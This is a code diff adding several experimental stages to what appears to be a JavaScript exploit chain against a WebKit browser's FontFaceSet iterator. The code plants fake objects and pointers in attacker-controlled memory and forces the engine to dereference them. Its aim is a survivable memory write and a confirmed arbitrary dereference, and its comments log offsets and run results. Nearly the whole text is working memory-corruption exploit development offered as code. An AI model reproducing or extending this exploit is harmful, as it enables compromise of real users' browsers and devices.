@@ -617,6 +617,510 @@ function phase3(){
   function hF64(h,o){var lo=hU32(h,o),hi=hU32(h,o+4);return (new Float64Array(new Uint32Array([lo,hi]).buffer))[0];}
   function hexF(v){var p=f64ToPair(v);return le32hex(p[0])+le32hex(p[1]);}
 
+  /* ==== mw=2: ITERATOR wrapper() deref -- m_wrapper@+0x68, zero gates ====
+     2026-12-07 design (GLM-5.3 review, double-checked against 7616.1.27):
+     FontFaceSet::Iterator::next() calls backing()[i].wrapper(ctx) on every
+     face in m_faces -- no family lookup, no ranges, no status filter
+     (FontFaceSet.cpp:98-102). CSSFontFaceSet::add() appends to m_faces
+     BEFORE the lookup table (CSSFontFaceSet.cpp:206-211), so the lane is
+     iterable regardless of m_families. wrapper() (CSSFontFace.cpp:519-528):
+     if (m_wrapper) return *m_wrapper.get();  -- guard-free in release.
+     *m_wrapper.get() = impl->m_ptr (impl+0x08); the Ref<FontFace> copy runs
+     the devirtualized (final) FontFace::ref() = ++m_refCount at m_ptr+0 --
+     a controlled, survivable increment.
+     m_wrapper offset: +0x68 on release (WeakHashSet is 16B in release,
+     WeakHashSet.h:198-200; FONTFACE_MEMBER_MAP arm A vs B, Fisher p=0.0019;
+     the old +0x78 was a checking-build layout error, poison void).
+     Fake geometry (all inside the lane, offsets from lane base):
+       lane+0x40..0x7F : fake FontFace head = byte copy of FO+0x00..0x3F
+                         (rc word at +0x40 is the increment TARGET)
+       lane+0x68       : m_wrapper slot = &fakeImpl (= selfL+0xA0)
+                         NOTE: +0x68 is fake byte 0x28 -- the plant
+                         overwrites FO+0x28 in the copy; the JS wrap is
+                         not known to read it (14.00 p789 carried a live
+                         +0x28 value and wrapped fine).
+       lane+0xA0       : fake WeakPtrImpl { rc=0x1000 @+0, pad, m_ptr @+8 }
+     Arms: CTRL (no plant) / A (m_ptr=lane+0x40, rc delta measured) /
+     B (m_ptr=0x400000000000 poison -- death proves the deref) /
+     C (slot +0x78 fallback, only if A and B are both silent).
+     Reading: A-AFTER present + rc delta = first survivable C++ write [M].
+     A-AFTER present + delta 0 = deref not taken at +0x68. B death after
+     B-GO = deref taken (destructive proof). CTRL must always survive. */
+  if(qint('mw',0)===2){
+    var foA=window.__F1.FO;
+    if(!foA||foA===0n){bs('F3-MW2-NOFO');}
+    else{
+      function le32b(b,off){return (b[off]|(b[off+1]<<8)|(b[off+2]<<16)|(b[off+3]<<24))>>>0;}
+      function mw2Plant(slotOff,implOff,mPtrVal){
+        restoreBufs();
+        for(var q=0;q<bufsL.length;q++){
+          var vb=bufsL[q][0];if(!vb)continue;
+          for(var h=0;h<0x40;h++)vb[0x40+h]=mw2Head[h];   /* fake FontFace head */
+          put32(vb,0x40,mw2Rc);                            /* increment target  */
+          put64(vb,slotOff,selfL+BigInt(implOff));         /* m_wrapper -> impl  */
+          put32(vb,implOff,0x1000);put32(vb,implOff+4,0);  /* impl rc (high)     */
+          put64(vb,implOff+8,mPtrVal);                     /* impl m_ptr         */
+        }
+      }
+      function mw2RcScan(tag){
+        for(var q=0;q<bufsL.length;q++){
+          var vb=bufsL[q][0];if(!vb)continue;
+          var rc0=le32b(vb,0x40);
+          if(rc0!==mw2Rc){bs('F3-MW2-'+tag+'-RCBUF-q='+q+'-rc='+rc0.toString(16)+'-want='+mw2Rc.toString(16));return rc0;}
+        }
+        bs('F3-MW2-'+tag+'-RCSCAN-NOMOVE');return null;
+      }
+      /* 1. read the real FontFace head (template for the fake) */
+      qA(foA,0x40);
+      var headHex=window.__readStyle(0x40);restoreBufs();
+      var mw2Head=new Uint8Array(0x40);
+      for(var hh=0;hh<0x40;hh++)mw2Head[hh]=parseInt(headHex.substr(hh*2,2),16);
+      var mw2Rc=le32b(mw2Head,0);
+      bs('F3-MW2-HEAD-rc='+mw2Rc.toString(16)+'-vptr='+headHex.substr(16,16));
+      /* 2. re-add the lane face so the iterator sees it (ADD-true 6/6) */
+      var added=false;try{document.fonts.add(faces[window.__F1.zi]);added=true;}catch(e){bs('F3-MW2-ADD-ERR');}
+      bs('F3-MW2-ADD-'+added);
+      /* 3. CTRL: iterator on the restored lane (m_wrapper = engine impl) */
+      var sz0=-1;try{sz0=document.fonts.size;}catch(e){}
+      bs('F3-MW2-CTRL-GO-size='+sz0);
+      var arrC=null;
+      try{arrC=Array.from(document.fonts);}catch(e){bs('F3-MW2-CTRL-THREW');}
+      bs('F3-MW2-CTRL-n='+(arrC?arrC.length:-1));
+      setTimeout(function(){bs('F3-MW2-CTRL-ALIVE-1s');},1000);
+      /* 4. ARM A: survivable increment -- m_ptr = lane+0x40 */
+      mw2Plant(0x68,0xA0,selfL+0x40n);
+      bs('F3-MW2-A-PLANTED-lane='+hex(selfL)+'-impl='+hex(selfL+0xA0n)+'-target='+hex(selfL+0x40n)+'-rc0='+mw2Rc.toString(16));
+      var arrA=null;
+      try{arrA=Array.from(document.fonts);}catch(e){bs('F3-MW2-A-THREW');}
+      bs('F3-MW2-A-AFTER-ITER-n='+(arrA?arrA.length:-1));
+      var rcA=mw2RcScan('A');
+      if(rcA!==null){
+        var dA=(rcA-mw2Rc)>>>0;
+        bs('F3-MW2-A-DELTA='+dA.toString(16)+(dA===2?'-REFCOUNT-INCREMENT-CONFIRMED':(dA===1?'-INC1':'')));
+      }
+      setTimeout(function(){bs('F3-MW2-A-ALIVE-1s');},1000);
+      /* 5. ARM B: poison -- m_ptr = unmapped VA; death here = deref happened */
+      mw2Plant(0x68,0xA0,0x400000000000n);
+      bs('F3-MW2-B-GO-m_ptr=0x400000000000');
+      try{Array.from(document.fonts);}catch(e){bs('F3-MW2-B-THREW');}
+      bs('F3-MW2-B-AFTER-ITER');           /* reaching here = m_ptr NOT derefed */
+      setTimeout(function(){bs('F3-MW2-B-ALIVE-1s');},1000);
+      /* 6. ARM C: fallback slot +0x78 (checking-build offset) */
+      if(rcA===null){
+        mw2Plant(0x78,0xB0,selfL+0x40n);
+        bs('F3-MW2-C-PLANTED-slot=0x78-impl=0xB0-target='+hex(selfL+0x40n));
+        try{Array.from(document.fonts);}catch(e){bs('F3-MW2-C-THREW');}
+        bs('F3-MW2-C-AFTER-ITER');
+        var rcC=mw2RcScan('C');
+        if(rcC!==null){bs('F3-MW2-C-DELTA='+(((rcC-mw2Rc)>>>0)).toString(16));}
+        setTimeout(function(){bs('F3-MW2-C-ALIVE-1s');},1000);
+      }
+      bs('F3-MW2-END');
+      return;
+    }
+  }
+
+  /* ==== mw=3: wrapper() deref with m_ptr = the REAL FO -- no fake FontFace, no wrap crash ====
+     mw=2 verdict (2026-12-09, 6/6 runs): CTRL survives, the fake-FontFace arm kills
+     during Array.from -- the deref path IS taken (slot +0x68 -> impl -> m_ptr), but
+     the toJS wrap of a fake FontFace does not survive on 14.10. mw=2 HEAD beacon
+     also proved the device layout: FO+0x00 = the full VP (low32 canon ...db28),
+     FO+0x08 = the WeakPtrFactory impl -- the rc/vptr order of the GLM design was
+     wrong for the device (vptr is at +0x00, jsrkamal2002's Dec-5 warning was right).
+     mw=3 removes the fake object entirely: m_ptr points at the REAL FO, so the
+     wrap is the engine's own and the only effect of our impl is the increment.
+       CTRL : lane restored (engine impl)  -> Array.from -> FO head re-read: the
+              u32 that moves +2 vs baseline reveals K, the real m_refCount offset.
+       A''  : OUR impl {rc=0x1000, m_ptr=FO real} at lane+0xA0, slot lane+0x68.
+              Wrap of the real FO survives -> FO head re-read: +2 more, via OUR
+              impl = the survivable increment, measured.
+       B    : same plant, m_ptr = 0x400000000000. If the slot is ours the ref()
+              writes to the unmapped VA and the process dies (no B-AFTER). If the
+              slot were NOT ours, B would survive using the engine impl -- so
+              A''-alive + B-dead is the pair that closes Finding 13.
+       C    : fallback slot +0x78 / impl +0xB0 (only if A'' shows no delta and B
+              survives). */
+  if(qint('mw',0)===3){
+    var foA=window.__F1.FO;
+    if(!foA||foA===0n){bs('F3-MW3-NOFO');}
+    else{
+      function mw3ReadHead(){
+        qA(foA,0x40);
+        var h=window.__readStyle(0x40);
+        restoreBufs();
+        return h;
+      }
+      function mw3Diff(a,b,tag){
+        var out='';
+        for(var o=0;o<0x40;o+=4){
+          var va=hU32(a,o),vb=hU32(b,o);
+          if(va!==vb){out+=(out?'|':'')+'+'+o.toString(16)+':'+va.toString(16)+'>'+vb.toString(16);}
+        }
+        bs('F3-MW3-'+tag+(out?(' '+out):' NOMOVE'));
+        return out;
+      }
+      /* re-add the lane face so the iterator sees it (ADD-true 6/6 in mw=2) */
+      var added=false;try{document.fonts.add(faces[window.__F1.zi]);added=true;}catch(e){bs('F3-MW3-ADD-ERR');}
+      bs('F3-MW3-ADD-'+added);
+      /* 1. baseline FO head */
+      var h0=mw3ReadHead();
+      bs('F3-MW3-H0-'+h0);
+      /* 2. CTRL: iterator on the restored lane (engine impl) */
+      var sz0=-1;try{sz0=document.fonts.size;}catch(e){}
+      bs('F3-MW3-CTRL-GO-size='+sz0);
+      var arrC=null;
+      try{arrC=Array.from(document.fonts);}catch(e){bs('F3-MW3-CTRL-THREW');}
+      bs('F3-MW3-CTRL-n='+(arrC?arrC.length:-1));
+      var h1=mw3ReadHead();
+      bs('F3-MW3-H1-'+h1);
+      var ctrlDiff=mw3Diff(h0,h1,'CTRL-DIFF');   /* expected: one u32 +2 = K */
+      /* 3. ARM A'': our impl, m_ptr = the REAL FO */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,foA);
+      }
+      bs('F3-MW3-A-GO-impl='+hex(selfL+0xA0n)+'-m_ptr=FO='+hex(foA));
+      var arrA=null;
+      try{arrA=Array.from(document.fonts);}catch(e){bs('F3-MW3-A-THREW');}
+      bs('F3-MW3-A-AFTER-ITER-n='+(arrA?arrA.length:-1));
+      var h2=mw3ReadHead();
+      bs('F3-MW3-H2-'+h2);
+      var aDiff=mw3Diff(h1,h2,'A-DIFF');          /* expected: same u32 +2 again */
+      var aDelta=(aDiff.indexOf(':')>=0);
+      setTimeout(function(){bs('F3-MW3-A-ALIVE-1s');},1000);
+      /* 4. ARM B: poison m_ptr -- death = our slot and our m_ptr were consumed */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,0x400000000000n);
+      }
+      bs('F3-MW3-B-GO-m_ptr=0x400000000000');
+      try{Array.from(document.fonts);}catch(e){bs('F3-MW3-B-THREW');}
+      bs('F3-MW3-B-AFTER-ITER');                  /* reaching here = slot NOT ours */
+      setTimeout(function(){bs('F3-MW3-B-ALIVE-1s');},1000);
+      /* 5. ARM C: fallback slot +0x78 / impl +0xB0 (only if A'' was silent) */
+      if(!aDelta){
+        restoreBufs();
+        for(var q=0;q<bufsL.length;q++){
+          var vb=bufsL[q][0];if(!vb)continue;
+          put64(vb,0x78,selfL+0xB0n);
+          put32(vb,0xB0,0x1000);put32(vb,0xB4,0);
+          put64(vb,0xB8,foA);
+        }
+        bs('F3-MW3-C-GO-slot=0x78-impl=0xB0-m_ptr=FO');
+        try{Array.from(document.fonts);}catch(e){bs('F3-MW3-C-THREW');}
+        bs('F3-MW3-C-AFTER-ITER');
+        var h3=mw3ReadHead();
+        bs('F3-MW3-H3-'+h3);
+        mw3Diff(h2,h3,'C-DIFF');
+        setTimeout(function(){bs('F3-MW3-C-ALIVE-1s');},1000);
+      }
+      bs('F3-MW3-END');
+      return;
+    }
+  }
+
+  /* ==== mw=4: same deref, window extended to cover the real refcount ====
+     mw=3 verdict (2026-12-09, 5/5): CTRL alive + A''(m_ptr=FO) alive, both NOMOVE
+     on FO..FO+0x3F; B(poison) KILLS 5/5 -> the +0x68 slot is ours and m_ptr is
+     consumed (the sanechkin79 poison discriminator). H0 also decoded the FO:
+     +0x00 = Client secondary VP (canon ...db28), +0x08 = WeakPtrFactory impl,
+     +0x10 = m_backing == the LANE (5/5) == FontFace+0x30, so FO = FontFace+0x20
+     (the Client subobject, offset-to-top -32). The FontFace m_refCount lives at
+     FontFace+0x00 == FO-0x20 -- outside the mw=3 read window. mw=4 widens the
+     window to FO-0x20..FO+0x40 and adds arm A2 whose m_ptr = FO-0x20 (the FULL
+     FontFace, exactly what the real m_wrapper impl points at).
+       H window read: qA(foA-0x20, 0x60).
+       CTRL: engine impl (m_ptr = full FontFace) -> diff should show the refcount
+             u32 +2 at window offset 0x00.
+       A2  : OUR impl {rc=0x1000, m_ptr=foA-0x20} -> wrap of the real full
+             FontFace survives -> same u32 +2 again via OUR impl = the survivable
+             increment, measured at the exact offset.
+       A'' : OUR impl {m_ptr=FO} (subobject) -> diagnostic: where does the ++ land?
+       B   : poison m_ptr -> death = the slot and the m_ptr are ours.
+       C   : fallback slot +0x78 / impl +0xB0 if A2 shows no delta and B survives. */
+  if(qint('mw',0)===4){
+    var foA=window.__F1.FO;
+    if(!foA||foA===0n){bs('F3-MW4-NOFO');}
+    else{
+      var foBase=foA-0x20n;
+      function mw4ReadHead(){
+        qA(foBase,0x60);
+        var h=window.__readStyle(0x60);
+        restoreBufs();
+        return h;
+      }
+      function mw4Diff(a,b,tag){
+        var out='';
+        for(var o=0;o<0x60;o+=4){
+          var va=hU32(a,o),vb=hU32(b,o);
+          if(va!==vb){out+=(out?'|':'')+'+'+o.toString(16)+':'+va.toString(16)+'>'+vb.toString(16);}
+        }
+        bs('F3-MW4-'+tag+(out?(' '+out):' NOMOVE'));
+        return out;
+      }
+      var added=false;try{document.fonts.add(faces[window.__F1.zi]);added=true;}catch(e){bs('F3-MW4-ADD-ERR');}
+      bs('F3-MW4-ADD-'+added);
+      /* 1. baseline */
+      var h0=mw4ReadHead();
+      bs('F3-MW4-H0-'+h0);
+      /* 2. CTRL: engine impl -> the wraps retain refs on the full FontFace */
+      var sz0=-1;try{sz0=document.fonts.size;}catch(e){}
+      bs('F3-MW4-CTRL-GO-size='+sz0);
+      var arrC=null;
+      try{arrC=Array.from(document.fonts);}catch(e){bs('F3-MW4-CTRL-THREW');}
+      bs('F3-MW4-CTRL-n='+(arrC?arrC.length:-1));
+      var h1=mw4ReadHead();
+      bs('F3-MW4-H1-'+h1);
+      var ctrlDiff=mw4Diff(h0,h1,'CTRL-DIFF');   /* expected: u32 at +0x00 (FontFace rc) +2 */
+      /* 3. ARM A2: OUR impl, m_ptr = the FULL FontFace (foBase) */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,foBase);
+      }
+      bs('F3-MW4-A2-GO-impl='+hex(selfL+0xA0n)+'-m_ptr=FULLFO='+hex(foBase));
+      var arrA=null;
+      try{arrA=Array.from(document.fonts);}catch(e){bs('F3-MW4-A2-THREW');}
+      bs('F3-MW4-A2-AFTER-ITER-n='+(arrA?arrA.length:-1));
+      var h2=mw4ReadHead();
+      bs('F3-MW4-H2-'+h2);
+      var a2Diff=mw4Diff(h1,h2,'A2-DIFF');       /* expected: same u32 +2 = via OUR impl */
+      var a2Delta=(a2Diff.indexOf(':')>=0);
+      setTimeout(function(){bs('F3-MW4-A2-ALIVE-1s');},1000);
+      /* 4. ARM B: poison -- death = slot and m_ptr are ours (sanechkin79 discriminator) */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,0x400000000000n);
+      }
+      bs('F3-MW4-B-GO-m_ptr=0x400000000000');
+      try{Array.from(document.fonts);}catch(e){bs('F3-MW4-B-THREW');}
+      bs('F3-MW4-B-AFTER-ITER');                  /* reaching here = slot NOT ours */
+      setTimeout(function(){bs('F3-MW4-B-ALIVE-1s');},1000);
+      /* 5. ARM C: fallback slot +0x78 / impl +0xB0 (only if A2 silent and B alive) */
+      if(!a2Delta){
+        restoreBufs();
+        for(var q=0;q<bufsL.length;q++){
+          var vb=bufsL[q][0];if(!vb)continue;
+          put64(vb,0x78,selfL+0xB0n);
+          put32(vb,0xB0,0x1000);put32(vb,0xB4,0);
+          put64(vb,0xB8,foBase);
+        }
+        bs('F3-MW4-C-GO-slot=0x78-impl=0xB0-m_ptr=FULLFO');
+        try{Array.from(document.fonts);}catch(e){bs('F3-MW4-C-THREW');}
+        bs('F3-MW4-C-AFTER-ITER');
+        var h3=mw4ReadHead();
+        bs('F3-MW4-H3-'+h3);
+        mw4Diff(h2,h3,'C-DIFF');
+        setTimeout(function(){bs('F3-MW4-C-ALIVE-1s');},1000);
+      }
+      bs('F3-MW4-END');
+      return;
+    }
+  }
+
+  /* ==== mw=5: byte-hunt for the wrapper() increment -- the surviving m_ptr + a 0x120 window ====
+     Consolidated mw=2/3/4 verdicts (2026-12-09, 17 runs):
+       m_ptr = FO (the Client subobject, FontFace+0x20)   -> ALIVE  (5/5) -- wrapperMap HIT:
+             the FO already has the faces[zi] JS wrapper, so toJS returns it cached and no
+             vtable is ever read; the Ref construction (the increment) still runs first.
+       m_ptr = FO-0x20 (the full FontFace)               -> DEAD   (6/6)
+       m_ptr = 0x400000000000 (poison)                    -> DEAD   (5/5) -- the +0x68 slot IS
+             ours and m_ptr IS consumed (sanechkin79's poison discriminator).
+       m_ptr = engine impl (CTRL)                         -> ALIVE, NOMOVE on every window
+             read so far (0x40 and 0x60 bytes) -- the snap impl never touches the FO.
+     The increment of the ALIVE arm (m_ptr=FO) has not been located because every window
+     read was <= 0x60 bytes. mw=5 reads ONE 0x120 window (FontFace+0x00..0xFF, i.e.
+     m_ptr-0x20 .. m_ptr+0xFF) before and after the surviving Array.from: the +2 must land
+     somewhere in it, and wherever it lands is the measured refcount offset -- Finding 13
+     closed [M] with the exact byte.
+       H window: qA(foA-0x20, 0x120), dlen = 0x120*3 (dec() zero-escape compensation).
+       CTRL -> H1 diff (expected NOMOVE, engine impl creates fresh wrappers);
+       A'' (m_ptr=FO, OUR impl) -> H2 diff: +2 somewhere = the increment, measured;
+       B (poison) -> death = slot+m_ptr are ours; C fallback slot +0x78. */
+  if(qint('mw',0)===5){
+    var foA=window.__F1.FO;
+    if(!foA||foA===0n){bs('F3-MW5-NOFO');}
+    else{
+      var foBase=foA-0x20n;
+      function mw5ReadHead(){
+        qA(foBase,0x120);
+        var h=window.__readStyle(0x120);
+        restoreBufs();
+        return h;
+      }
+      function mw5Diff(a,b,tag){
+        var out='';
+        for(var o=0;o<0x120;o+=4){
+          var va=hU32(a,o),vb=hU32(b,o);
+          if(va!==vb){out+=(out?'|':'')+'+'+o.toString(16)+':'+va.toString(16)+'>'+vb.toString(16);}
+        }
+        bs('F3-MW5-'+tag+(out?(' '+out):' NOMOVE'));
+        return out;
+      }
+      var added=false;try{document.fonts.add(faces[window.__F1.zi]);added=true;}catch(e){bs('F3-MW5-ADD-ERR');}
+      bs('F3-MW5-ADD-'+added);
+      /* 1. baseline (full window) */
+      var h0=mw5ReadHead();
+      bs('F3-MW5-H0L-'+h0.substr(0,192));
+      bs('F3-MW5-H0H-'+h0.substr(192));
+      /* 2. CTRL: engine impl */
+      var sz0=-1;try{sz0=document.fonts.size;}catch(e){}
+      bs('F3-MW5-CTRL-GO-size='+sz0);
+      var arrC=null;
+      try{arrC=Array.from(document.fonts);}catch(e){bs('F3-MW5-CTRL-THREW');}
+      bs('F3-MW5-CTRL-n='+(arrC?arrC.length:-1));
+      var h1=mw5ReadHead();
+      mw5Diff(h0,h1,'CTRL-DIFF');
+      /* 3. ARM A'': OUR impl, m_ptr = FO (the Client subobject -- the ALIVE target) */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,foA);
+      }
+      bs('F3-MW5-A-GO-impl='+hex(selfL+0xA0n)+'-m_ptr=FO='+hex(foA));
+      var arrA=null;
+      try{arrA=Array.from(document.fonts);}catch(e){bs('F3-MW5-A-THREW');}
+      bs('F3-MW5-A-AFTER-ITER-n='+(arrA?arrA.length:-1));
+      var h2=mw5ReadHead();
+      mw5Diff(h1,h2,'A-DIFF');               /* expected: one u32 +2 = the increment, located */
+      var aDelta=null;
+      setTimeout(function(){bs('F3-MW5-A-ALIVE-1s');},1000);
+      /* 4. ARM B: poison */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,0x400000000000n);
+      }
+      bs('F3-MW5-B-GO-m_ptr=0x400000000000');
+      try{Array.from(document.fonts);}catch(e){bs('F3-MW5-B-THREW');}
+      bs('F3-MW5-B-AFTER-ITER');
+      setTimeout(function(){bs('F3-MW5-B-ALIVE-1s');},1000);
+      /* 5. ARM C: fallback slot +0x78 / impl +0xB0 */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x78,selfL+0xB0n);
+        put32(vb,0xB0,0x1000);put32(vb,0xB4,0);
+        put64(vb,0xB8,foA);
+      }
+      bs('F3-MW5-C-GO-slot=0x78-impl=0xB0-m_ptr=FO');
+      try{Array.from(document.fonts);}catch(e){bs('F3-MW5-C-THREW');}
+      bs('F3-MW5-C-AFTER-ITER');
+      var h3=mw5ReadHead();
+      mw5Diff(h2,h3,'C-DIFF');
+      setTimeout(function(){bs('F3-MW5-C-ALIVE-1s');},1000);
+      bs('F3-MW5-END');
+      return;
+    }
+  }
+
+  /* ==== mw=6: the byte-hunt, tiled -- 3 valid 0x40 windows covering m_ptr-0x20..m_ptr+0x7F ====
+     mw=5 lesson: readStyle breaks past ~0x60-0x70 bytes (the 0x120 read returned the
+     engine's error text "|this|.constructor is not an Object or undefined" -- the same
+     artifact sanechkin79 hit). Valid windows read so far cover FontFace+0x00..0x5F and
+     none of them moved. The never-read gap is FontFace+0x60..0x9F (m_ptr+0x40..+0x7F
+     of the surviving arm). mw=6 tiles three separate 0x40 reads (each inside the cap):
+       W1 = foA-0x20  (FontFace+0x00..0x3F, m_ptr-0x20..+0x1F)
+       W2 = foA+0x00  (FontFace+0x20..0x5F, m_ptr+0x00..+0x3F)
+       W3 = foA+0x40  (FontFace+0x60..0x9F, m_ptr+0x40..+0x7F)   <- the gap
+     read pre/post around the ALIVE arm (m_ptr=FO), diff each window; the +2 must land
+     in one of them = Finding 13 [M] with the exact offset. CTRL skipped (characterized
+     NOMOVE 11/11); B poison re-confirms the slot; C tests +0x78. */
+  if(qint('mw',0)===6){
+    var foA=window.__F1.FO;
+    if(!foA||foA===0n){bs('F3-MW6-NOFO');}
+    else{
+      var mw6Win=[foA-0x20n,foA,foA+0x40n];
+      function mw6Read(off){
+        qA(off,0x40);
+        var h=window.__readStyle(0x40);
+        restoreBufs();
+        return h;
+      }
+      function mw6Diff(a,b,tag){
+        var out='';
+        for(var o=0;o<0x40;o+=4){
+          var va=hU32(a,o),vb=hU32(b,o);
+          if(va!==vb){out+=(out?'|':'')+'+'+o.toString(16)+':'+va.toString(16)+'>'+vb.toString(16);}
+        }
+        bs('F3-MW6-'+tag+(out?(' '+out):' NOMOVE'));
+        return out;
+      }
+      var added=false;try{document.fonts.add(faces[window.__F1.zi]);added=true;}catch(e){bs('F3-MW6-ADD-ERR');}
+      bs('F3-MW6-ADD-'+added);
+      /* pre-read the three windows */
+      var pre=[];
+      for(var w=0;w<3;w++){pre[w]=mw6Read(mw6Win[w]);bs('F3-MW6-PREW'+(w+1)+'-'+pre[w]);}
+      /* ARM A'': our impl, m_ptr = FO (the ALIVE target) */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,foA);
+      }
+      bs('F3-MW6-A-GO-impl='+hex(selfL+0xA0n)+'-m_ptr=FO='+hex(foA));
+      var arrA=null;
+      try{arrA=Array.from(document.fonts);}catch(e){bs('F3-MW6-A-THREW');}
+      bs('F3-MW6-A-AFTER-ITER-n='+(arrA?arrA.length:-1));
+      /* post-read + diff each window */
+      var aDelta=false;
+      for(var w=0;w<3;w++){
+        var post=mw6Read(mw6Win[w]);
+        var d=mw6Diff(pre[w],post,'A-W'+(w+1)+'-DIFF');
+        if(d.indexOf(':')>=0)aDelta=true;
+      }
+      if(aDelta){bs('F3-MW6-A-INCREMENT-LOCATED');}
+      setTimeout(function(){bs('F3-MW6-A-ALIVE-1s');},1000);
+      /* ARM B: poison */
+      restoreBufs();
+      for(var q=0;q<bufsL.length;q++){
+        var vb=bufsL[q][0];if(!vb)continue;
+        put64(vb,0x68,selfL+0xA0n);
+        put32(vb,0xA0,0x1000);put32(vb,0xA4,0);
+        put64(vb,0xA8,0x400000000000n);
+      }
+      bs('F3-MW6-B-GO-m_ptr=0x400000000000');
+      try{Array.from(document.fonts);}catch(e){bs('F3-MW6-B-THREW');}
+      bs('F3-MW6-B-AFTER-ITER');
+      setTimeout(function(){bs('F3-MW6-B-ALIVE-1s');},1000);
+      /* ARM C: fallback slot +0x78 / impl +0xB0 (only if A was silent) */
+      if(!aDelta){
+        restoreBufs();
+        for(var q=0;q<bufsL.length;q++){
+          var vb=bufsL[q][0];if(!vb)continue;
+          put64(vb,0x78,selfL+0xB0n);
+          put32(vb,0xB0,0x1000);put32(vb,0xB4,0);
+          put64(vb,0xB8,foA);
+        }
+        bs('F3-MW6-C-GO-slot=0x78-impl=0xB0-m_ptr=FO');
+        try{Array.from(document.fonts);}catch(e){bs('F3-MW6-C-THREW');}
+        bs('F3-MW6-C-AFTER-ITER');
+        var cpost=[];
+        for(var w=0;w<3;w++){cpost[w]=mw6Read(mw6Win[w]);mw6Diff(pre[w],cpost[w],'C-W'+(w+1)+'-DIFF');}
+        setTimeout(function(){bs('F3-MW6-C-ALIVE-1s');},1000);
+      }
+      bs('F3-MW6-END');
+      return;
+    }
+  }
+
+
   /* ==== JSC ARGS-CHANNEL TEST (§7 lead, 12-02) ====
      00:07 dump: the 6 doubles of setTransform(a..f) sit intact in the JSC
      heap right after the StringImpl of the beacon URL (bs = sync XHR).
